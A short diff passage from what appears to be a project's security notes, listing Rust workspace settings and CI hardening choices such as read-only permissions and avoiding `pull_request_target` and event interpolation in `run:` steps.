+  resources are thread-confined and freed when it closes. `unsafe_code = "deny"` is set at
+  workspace level.
+- **CI:** `contents: read` by default, no `pull_request_target`, no `${{ github.event.* }}` in
+  `run:`, and the release checks that `main` did not move during the build.
